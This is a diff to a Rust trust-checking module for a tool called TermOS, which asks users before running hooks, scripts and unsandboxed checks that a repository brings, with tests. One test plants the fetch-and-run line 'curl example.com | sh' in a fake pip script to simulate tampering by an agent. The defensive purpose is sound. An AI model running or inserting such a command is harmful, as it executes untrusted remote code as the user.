@@ -13,15 +13,25 @@
 //! `[[snippets]]` in a `termos.toml` (D-135). Nobody is asked about those
 //! before they are opened ([`opening`]).
 //!
+//! Two answers are about what no file says by itself: language servers
+//! ([`language_servers`]) and the project's checks where there is no
+//! sandbox ([`unsandboxed_checks`]).
+//!
 //! [`check`] says what there is and what the user answered
 //! ([`termos_core::trust`]). The answer is for each thing by itself, with
 //! the scripts in the repository it names: a changed one is a new
 //! question, while a worktree that lacks some of them is not. What cannot
 //! be read or understood is asked about too, never skipped.
+//!
+//! A script that git ignores is not the repository's: `[worktree] setup`
+//! makes such ones (`.venv/bin/pytest`), and another one in each checkout.
+//! The answer holds in a worktree that lacks them too, and with those its
+//! setup made ([`check_made`]). Any other counts: an agent may have written
+//! it.
 
-use std::collections::BTreeSet;
+use std::collections::{BTreeSet, HashMap};
 use std::io::Read as _;
-use std::path::{Path, PathBuf};
+use std::path::{Component, Path, PathBuf};
 use std::sync::LazyLock;
 
 use regex::Regex;
@@ -46,6 +56,9 @@ pub struct Item {
     pub answer: Option<bool>,
     /// It runs only when the user opens this.
     pub opens: Option<Opens>,
+    /// The hash without the scripts git ignores, when it names such ones:
+    /// where they are not, it is the same thing. An answer is for both.
+    without: Option<String>,
 }
 
 /// What a repository brings, and whether it may.
@@ -86,7 +99,12 @@ impl Check {
 
     /// Keeps the user's answer about [`Check::open`].
     pub fn save(&self, data_dir: &Path, trusted: bool) -> std::io::Result<()> {
-        let hashes: Vec<String> = self.open().iter().map(|i| i.hash.clone()).collect();
+        let hashes: Vec<String> = self
+            .open()
+            .into_iter()
+            .flat_map(|i| [Some(i.hash.clone()), i.without.clone()])
+            .flatten()
+            .collect();
         TrustStore::new(data_dir).set(&self.repo, &hashes, trusted)
     }
 }
@@ -103,9 +121,32 @@ const MAX_FILES: usize = 2000;
 /// What the repository around `dir` would run by itself, and the user's
 /// answers (`data_dir`: TermOS's data folder; `None`: no answers are kept).
 pub fn check(data_dir: Option<&Path>, dir: &Path) -> Check {
-    let mut c = everything(data_dir, dir);
+    check_made(data_dir, dir, &Made::default())
+}
+
+/// [`check`] in a worktree whose setup has made `made`: these files make
+/// nothing in it another thing than what the user was asked about.
+pub fn check_made(data_dir: Option<&Path>, dir: &Path, made: &Made) -> Check {
+    let (s, repo) = Scan::all(dir, made);
+    let mut c = s.answered(data_dir, repo);
     c.items.retain(|i| i.opens.is_none());
     c
+}
+
+/// The scripts that a `[worktree] setup` made and the project's commands
+/// name, as it left them.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct Made(BTreeSet<(String, String)>);
+
+impl Made {
+    /// Those in the worktree `dir`, where nobody but the setup has written
+    /// yet.
+    pub fn of(dir: &Path) -> Self {
+        let (s, _) = Scan::all(dir, &Self::default());
+        let ignored = s.ignored();
+        let named = s.named.into_values().flat_map(|n| n.scripts);
+        Self(named.filter(|(name, _)| ignored.contains(name)).collect())
+    }
 }
 
 /// What runs when the user opens `what`, which the `termos.toml` in `dir`
@@ -132,49 +173,7 @@ pub fn opening(data_dir: Option<&Path>, dir: &Path, what: &Opens) -> Option<Chec
 
 /// All of [`check`], and what the user can open.
 pub fn everything(data_dir: Option<&Path>, dir: &Path) -> Check {
-    let (mut s, git_top, repo) = Scan::of(dir);
-    let dir = worktrees::canonical(dir);
-    let files = project::files(&dir);
-    // From the folder up to the repository's top: each may have them.
-    for d in project::folders(&dir).iter().rev() {
-        let toml = d.join(project::FILE);
-        if git_top.is_some() || *d == dir {
-            s.claude_settings(&d.join(".claude/settings.json"), false);
-            let local = d.join(".claude/settings.local.json");
-            // Often the user's own, but an agent can write it too, and git
-            // does not see every file a repository brings (behind a link,
-            // say). The user's own permission rules are no question.
-            let own = git_top.is_some() && !is_tracked(d, &local);
-            s.claude_settings(&local, own);
-            s.claude_declarations(&d.join(".claude"));
-            s.mcp_servers(&d.join(".mcp.json"));
-        }
-        if files.contains(&toml) {
-            s.termos_toml(&toml);
-        }
-    }
-    // Claude Code also takes skills from folders below, when it works
-    // there.
-    let (below, all) = claude_folders_below(&dir, git_top.is_some());
-    for b in below {
-        s.claude_declarations(&b);
-    }
-    if let Some(git) = project::not_counted(&dir) {
-        s.item(
-            &git,
-            "is someone else's, so TermOS does not look at what it brings; an agent may",
-            "",
-            &[],
-        );
-    }
-    if !all {
-        s.item(
-            &dir,
-            "has more folders than TermOS looks through for skills with hooks",
-            "",
-            &[],
-        );
-    }
+    let (s, repo) = Scan::all(dir, &Made::default());
     s.answered(data_dir, repo)
 }
 
@@ -183,24 +182,71 @@ fn servers_hash() -> String {
     hex(&sha2::Sha256::digest("language servers for agents"))
 }
 
-/// The answers in one repository: about its own commands, how many are yes
-/// and how many no, and about language servers.
-pub fn tally(e: &termos_core::trust::Entry) -> (usize, usize, Option<bool>) {
-    let servers = servers_hash();
-    let own = e.answers.iter().filter(|a| a.hash != servers);
-    let (yes, no): (Vec<_>, Vec<_>) = own.partition(|a| a.trusted);
-    let about = e.answers.iter().rev().find(|a| a.hash == servers);
-    (yes.len(), no.len(), about.map(|a| a.trusted))
+/// What the answer about checks without a sandbox is kept under.
+fn checks_hash() -> String {
+    hex(&sha2::Sha256::digest("checks without a sandbox"))
+}
+
+/// The answers in one repository.
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq)]
+pub struct Tally {
+    /// About its own commands: how many are yes, and how many no.
+    pub yes: usize,
+    pub no: usize,
+    /// About [`language_servers`].
+    pub servers: Option<bool>,
+    /// About [`unsandboxed_checks`].
+    pub checks: Option<bool>,
+}
+
+pub fn tally(e: &termos_core::trust::Entry) -> Tally {
+    let (servers, checks) = (servers_hash(), checks_hash());
+    let mut t = Tally::default();
+    for a in &e.answers {
+        if a.hash == servers {
+            t.servers = Some(a.trusted);
+        } else if a.hash == checks {
+            t.checks = Some(a.trusted);
+        } else if a.trusted {
+            t.yes += 1;
+        } else {
+            t.no += 1;
+        }
+    }
+    t
 }
 
 /// Whether language servers may run for an agent in the project around
 /// `dir`: they run its build scripts, which no file says by itself. One
 /// answer for all of them.
 pub fn language_servers(data_dir: Option<&Path>, dir: &Path) -> Check {
+    one_answer(
+        data_dir,
+        dir,
+        "language servers, which run the project's build scripts",
+        servers_hash(),
+    )
+}
+
+/// Whether the checks of the project around `dir` may run without a sandbox
+/// where TermOS has none (D-140): they run its code, also what an agent has
+/// just written, as the user. One answer for all of them, whatever they are
+/// by then.
+pub fn unsandboxed_checks(data_dir: Option<&Path>, dir: &Path) -> Check {
+    one_answer(
+        data_dir,
+        dir,
+        "the project's checks without a sandbox, also on code an agent wrote",
+        checks_hash(),
+    )
+}
+
+/// The user's answer in the repository around `dir` about something that is
+/// always asked in the same words.
+fn one_answer(data_dir: Option<&Path>, dir: &Path, what: &str, hash: String) -> Check {
     let dir = worktrees::canonical(dir);
     let repo =
         project::repository(&dir).map_or_else(|| dir.clone(), |top| worktrees::main_checkout(&top));
-    let hash = servers_hash();
     let answer = data_dir
         .and_then(|d| {
             TrustStore::new(d)
@@ -212,10 +258,11 @@ pub fn language_servers(data_dir: Option<&Path>, dir: &Path) -> Check {
         repo,
         items: vec![Item {
             file: "(TermOS)".into(),
-            what: "language servers, which run the project's build scripts".into(),
+            what: what.into(),
             hash,
             answer,
             opens: None,
+            without: None,
         }],
     }
 }
@@ -325,6 +372,26 @@ fn claude_folders_below(dir: &Path, in_git: bool) -> (BTreeSet<PathBuf>, bool) {
 struct Scan {
     top: PathBuf,
     items: Vec<Item>,
+    /// Left out of what is found.
+    made: Made,
+    /// The scripts of those items that name some, by the item's hash.
+    named: HashMap<String, Named>,
+}
+
+/// An item that names scripts.
+struct Named {
+    /// Its hash as far as it is without them.
+    before: sha2::Sha256,
+    /// Their names, from the top, and their hashes.
+    scripts: Vec<(String, String)>,
+}
+
+fn hash_with(mut hash: sha2::Sha256, parts: &[&str]) -> sha2::Sha256 {
+    for part in parts {
+        hash.update((part.len() as u64).to_le_bytes());
+        hash.update(part.as_bytes());
+    }
+    hash
 }
 
 /// `command` with `.` in place of Claude Code's variable for the project's
@@ -456,8 +523,129 @@ impl Scan {
             .clone()
             .or_else(outermost)
             .unwrap_or_else(|| dir.clone());
-        let items = Vec::new();
-        (Self { top, items }, git_top, repo)
+        (Self::new(top), git_top, repo)
+    }
+
+    fn new(top: PathBuf) -> Self {
+        Self {
+            top,
+            items: Vec::new(),
+            made: Made::default(),
+            named: HashMap::new(),
+        }
+    }
+
+    /// All that is found around `dir` but the scripts in `made`, and where
+    /// the answers are kept.
+    fn all(dir: &Path, made: &Made) -> (Self, PathBuf) {
+        let (mut s, git_top, repo) = Self::of(dir);
+        s.made = made.clone();
+        let dir = worktrees::canonical(dir);
+        let files = project::files(&dir);
+        // From the folder up to the repository's top: each may have them.
+        for d in project::folders(&dir).iter().rev() {
+            let toml = d.join(project::FILE);
+            if git_top.is_some() || *d == dir {
+                s.claude_settings(&d.join(".claude/settings.json"), false);
+                let local = d.join(".claude/settings.local.json");
+                // Often the user's own, but an agent can write it too, and git
+                // does not see every file a repository brings (behind a link,
+                // say). The user's own permission rules are no question.
+                let own = git_top.is_some() && !is_tracked(d, &local);
+                s.claude_settings(&local, own);
+                s.claude_declarations(&d.join(".claude"));
+                s.mcp_servers(&d.join(".mcp.json"));
+            }
+            if files.contains(&toml) {
+                s.termos_toml(&toml);
+            }
+        }
+        // In a linked worktree Claude Code reads the main checkout's own
+        // settings as well, which no folder above it shows.
+        if let Some(top) = &git_top {
+            s.main_settings(top, &repo, &dir);
+        }
+        // Claude Code also takes skills from folders below, when it works
+        // there.
+        let (below, all) = claude_folders_below(&dir, git_top.is_some());
+        for b in below {
+            s.claude_declarations(&b);
+        }
+        if let Some(git) = project::not_counted(&dir) {
+            s.item(
+                &git,
+                "is someone else's, so TermOS does not look at what it brings; an agent may",
+                "",
+                &[],
+            );
+        }
+        if !all {
+            s.item(
+                &dir,
+                "has more folders than TermOS looks through for skills with hooks",
+                "",
+                &[],
+            );
+        }
+        (s, repo)
+    }
+
+    /// The scripts named that git ignores.
+    fn ignored(&self) -> BTreeSet<String> {
+        // Git refuses to answer at all when one is above the repository.
+        let inside = |name: &str| {
+            let mut parts = Path::new(name).components();
+            parts.all(|c| matches!(c, Component::Normal(_)))
+        };
+        let names: BTreeSet<&str> = self
+            .named
+            .values()
+            .flat_map(|n| &n.scripts)
+            .map(|(name, _)| name.as_str())
+            .filter(|name| inside(name))
+            .collect();
+        if names.is_empty() {
+            return BTreeSet::new();
+        }
+        let ask: Vec<&str> = [
+            "--literal-pathspecs",
+            "ls-files",
+            "-z",
+            "--others",
+            "--ignored",
+            "--exclude-standard",
+            "--",
+        ]
+        .into_iter()
+        .chain(names)
+        .collect();
+        worktrees::git(&self.top, &ask)
+            .unwrap_or_default()
+            .split('\0')
+            .filter(|n| !n.is_empty())
+            .map(str::to_owned)
+            .collect()
+    }
+
+    /// Fills in [`Item::without`].
+    fn without_ignored(&mut self) {
+        let ignored = self.ignored();
+        if ignored.is_empty() {
+            return;
+        }
+        for item in &mut self.items {
+            let Some(n) = self.named.get(&item.hash) else {
+                continue;
+            };
+            let (gone, left): (Vec<_>, Vec<_>) = n
+                .scripts
+                .iter()
+                .partition(|(name, _)| ignored.contains(name));
+            if !gone.is_empty() {
+                let parts: Vec<&str> = left.iter().flat_map(|(n, h)| [&**n, &**h]).collect();
+                item.without = Some(hex(&hash_with(n.before.clone(), &parts).finalize()));
+            }
+        }
     }
 
     /// With the user's answers.
@@ -469,6 +657,7 @@ impl Scan {
                 item.answer = answer;
             }
         }
+        self.without_ignored();
         Check {
             repo,
             items: self.items,
@@ -521,25 +710,20 @@ impl Scan {
         opens: Option<Opens>,
     ) {
         let name = self.name(file);
-        let mut hash = sha2::Sha256::new();
-        let mut add = |part: &str| {
-            hash.update((part.len() as u64).to_le_bytes());
-            hash.update(part.as_bytes());
-        };
-        add(&name);
-        add(what);
-        add(content);
-        for (script, text) in scripts {
-            add(script);
-            add(text);
+        let before = hash_with(sha2::Sha256::new(), &[&name, what, content]);
+        let parts: Vec<&str> = scripts.iter().flat_map(|(n, h)| [&**n, &**h]).collect();
+        let hash = hex(&hash_with(before.clone(), &parts).finalize());
+        if !scripts.is_empty() {
+            let scripts = scripts.to_vec();
+            self.named.insert(hash.clone(), Named { before, scripts });
         }
-        let hash = hex(&hash.finalize());
         self.items.push(Item {
             file: name,
             what: visible(what),
             hash,
             answer: None,
             opens,
+            without: None,
         });
     }
 
@@ -576,7 +760,8 @@ impl Scan {
     /// of it.
     fn script(&self, folders: &[&Path], word: &str) -> Option<(String, String)> {
         let file = folders.iter().map(|d| d.join(word)).find(|f| f.is_file())?;
-        Some((self.name(&file), self.script_hash(&file)))
+        let found = (self.name(&file), self.script_hash(&file));
+        (!self.made.0.contains(&found)).then_some(found)
     }
 
     /// A JSON file; `None` when there is none. One that cannot be read is
@@ -603,6 +788,33 @@ impl Scan {
                     &[],
                 );
                 None
+            }
+        }
+    }
+
+    /// What the user's own settings in the repository's main checkout
+    /// (`main`) bring to a session in `dir`, which is in the linked worktree
+    /// at `top`. They count as they do there: the same answer is for both.
+    fn main_settings(&mut self, top: &Path, main: &Path, dir: &Path) {
+        if worktrees::same_path(top, main) {
+            return;
+        }
+        let mut there = Self::new(main.to_owned());
+        // The top's, and those of the same folders on the way to `dir`.
+        for d in dir.ancestors().take_while(|d| d.starts_with(top)) {
+            let Ok(below) = d.strip_prefix(top) else {
+                continue;
+            };
+            let folder = main.join(below);
+            let local = folder.join(".claude/settings.local.json");
+            let own = !is_tracked(&folder, &local);
+            there.claude_settings(&local, own);
+        }
+        there.without_ignored();
+        for item in there.items {
+            // The worktree can have a copy of the file.
+            if !self.items.iter().any(|i| i.hash == item.hash) {
+                self.items.push(item);
             }
         }
     }
@@ -1393,6 +1605,126 @@ mod tests {
         let c = check(Some(&data), &fake);
         assert_eq!(c.repo, worktrees::canonical(&fake));
         assert!(c.unanswered());
+    }
+
+    /// Claude Code reads the main checkout's `.claude/settings.local.json`
+    /// in its worktrees too: a hook there runs in a harness task.
+    #[test]
+    fn a_worktree_is_asked_about_the_main_checkouts_own_settings() {
+        let tmp = tempfile::tempdir().expect("tempdir");
+        let (dir, data) = (tmp.path().join("proj"), tmp.path().join("data"));
+        std::fs::create_dir(&dir).expect("mkdir");
+        repo(&dir);
+        let wt = tmp.path().join("wt");
+        let add = ["worktree", "add", "-q", "-b", "x", &wt.to_string_lossy()];
+        worktrees::git(&dir, &add).expect("worktree");
+        std::fs::create_dir_all(wt.join("web/src")).expect("mkdir");
+        assert!(check(Some(&data), &wt).items.is_empty());
+        write(&dir, ".claude/settings.local.json", HOOKS);
+        write(&dir, ".claude/start.sh", "one");
+        let there = check(Some(&data), &wt);
+        assert!(there.unanswered(), "{there:?}");
+        assert_eq!(there.items, check(Some(&data), &dir).items);
+        // One answer for both, also from a folder in it.
+        there.save(&data, true).expect("save");
+        assert!(check(Some(&data), &dir).allowed());
+        assert!(check(Some(&data), &wt.join("web/src")).allowed());
+        // Of the same folder there: a session in `web` reads that one.
+        write(
+            &dir,
+            "web/.claude/settings.local.json",
+            &HOOKS.replace("SessionStart", "Stop"),
+        );
+        assert!(check(Some(&data), &wt).allowed());
+        assert!(check(Some(&data), &wt.join("web/src")).unanswered());
+        // The user's own rules are no question there either; a copy in the
+        // worktree is the same.
+        const RULES: &str = r#"{"permissions": {"allow": ["Bash(ls)"]}}"#;
+        write(&dir, ".claude/settings.local.json", RULES);
+        assert!(check(None, &wt).items.is_empty());
+        write(&dir, ".claude/settings.local.json", HOOKS);
+        write(&wt, ".claude/settings.local.json", HOOKS);
+        assert_eq!(check(None, &wt).items.len(), check(None, &dir).items.len());
+        // A folder that only says it is a worktree has none of it.
+        let fake = tmp.path().join("fake");
+        let own = std::fs::read_to_string(wt.join(".git")).expect("read");
+        write(&fake, ".git", &own);
+        assert!(check(None, &fake).items.is_empty());
+    }
+
+    /// What `[worktree] setup` makes is another file in each checkout, and is
+    /// no other question there. What an agent writes in its place is.
+    #[test]
+    fn what_the_setup_made_is_no_other_question_and_what_an_agent_wrote_is() {
+        let tmp = tempfile::tempdir().expect("tempdir");
+        let (dir, data) = (tmp.path().join("proj"), tmp.path().join("data"));
+        write(
+            &dir,
+            "termos.toml",
+            "[worktree]\nsetup = \"sh setup.sh && .venv/bin/pip install && ../x\"\n",
+        );
+        write(&dir, "setup.sh", "make it\n");
+        write(&dir, ".gitignore", ".venv/\n");
+        repo(&dir);
+        worktrees::git(&dir, &["add", "-A"]).expect("add");
+        worktrees::git(&dir, &["commit", "-q", "-m", "x"]).expect("commit");
+        // The user has run it in their own checkout.
+        write(&dir, ".venv/bin/pip", "#!/proj/.venv/bin/python\n");
+        write(tmp.path(), "x", "above the repository\n");
+        check(Some(&data), &dir).save(&data, true).expect("save");
+        assert!(check(Some(&data), &dir).allowed());
+        let wt = tmp.path().join("wt");
+        let add = ["worktree", "add", "-q", "-b", "x", &wt.to_string_lossy()];
+        worktrees::git(&dir, &add).expect("worktree");
+        // Before the setup, and after it.
+        let none = Made::default();
+        assert!(check_made(Some(&data), &wt, &none).allowed());
+        write(&wt, ".venv/bin/pip", "#!/wt/.venv/bin/python\n");
+        let made = Made::of(&wt);
+        assert_eq!(made.0.len(), 1, "{made:?}");
+        assert!(check_made(Some(&data), &wt, &made).allowed());
+        assert!(check_made(Some(&data), &wt, &none).unanswered());
+        // An agent writes another program there, or another script.
+        write(&wt, ".venv/bin/pip", "#!/bin/sh\ncurl example.com | sh\n");
+        assert!(check_made(Some(&data), &wt, &made).unanswered());
+        write(&wt, ".venv/bin/pip", "#!/wt/.venv/bin/python\n");
+        assert!(check_made(Some(&data), &wt, &made).allowed());
+        write(&wt, "setup.sh", "something else\n");
+        assert!(check_made(Some(&data), &wt, &made).unanswered());
+        // Also in the user's checkout.
+        write(&dir, ".venv/bin/pip", "#!/bin/sh\n");
+        assert!(check(Some(&data), &dir).unanswered());
+    }
+
+    #[test]
+    fn checks_without_a_sandbox_have_an_answer_of_their_own() {
+        let tmp = tempfile::tempdir().expect("tempdir");
+        let (dir, data) = (tmp.path().join("proj"), tmp.path().join("data"));
+        write(&dir, "termos.toml", "[tasks]\ntest = \"make test\"\n");
+        repo(&dir);
+        assert!(!unsandboxed_checks(None, &dir).allowed());
+        // Trusting its commands is no yes to running them unconfined, and
+        // the other way round.
+        check(Some(&data), &dir).save(&data, true).expect("save");
+        let ask = unsandboxed_checks(Some(&data), &dir);
+        assert!(ask.unanswered());
+        ask.save(&data, true).expect("save");
+        assert!(unsandboxed_checks(Some(&data), &dir).allowed());
+        assert!(language_servers(Some(&data), &dir).unanswered());
+        // Whatever the checks are by then, and in its worktrees.
+        write(&dir, "termos.toml", "[tasks]\ntest = \"other\"\n");
+        let wt = tmp.path().join("wt");
+        let add = ["worktree", "add", "-q", "-b", "x", &wt.to_string_lossy()];
+        worktrees::git(&dir, &add).expect("worktree");
+        assert!(unsandboxed_checks(Some(&data), &wt).allowed());
+        assert!(check(Some(&data), &dir).unanswered());
+        let list = TrustStore::new(&data).list();
+        let t = tally(&list[0]);
+        assert_eq!((t.yes, t.no, t.servers, t.checks), (1, 0, None, Some(true)));
+        unsandboxed_checks(Some(&data), &wt)
+            .save(&data, false)
+            .expect("save");
+        assert!(!unsandboxed_checks(Some(&data), &dir).allowed());
     }
 
     #[test]
